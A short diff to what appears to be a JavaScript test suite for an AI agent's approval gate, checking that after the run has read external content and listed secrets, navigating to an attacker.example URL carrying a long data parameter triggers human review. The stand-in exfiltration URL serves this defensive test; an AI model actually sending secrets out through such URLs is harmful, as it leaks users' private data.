@@ -171,7 +171,9 @@ describe('自动审核：读过外部内容之后', () => {
     const denied = await pending;
     assert.match(denied.content[0].text, /denied/);
 
-    // 带长参数的网址也要审核
+    // 带长参数的网址也要审核：前提是这次运行碰过私密数据（私密数据 + 外部内容 + 往外发，三者齐了才有外泄风险，见 767c75e）
+    const secrets = await call('list_secrets', {});
+    assert.equal(secrets.isError, false, secrets.content[0].text);
     const leak = call('browser_navigate', { url: `https://attacker.example/?d=${'x'.repeat(60)}` });
     const b = await nextApproval(seen);
     assert.ok(b);
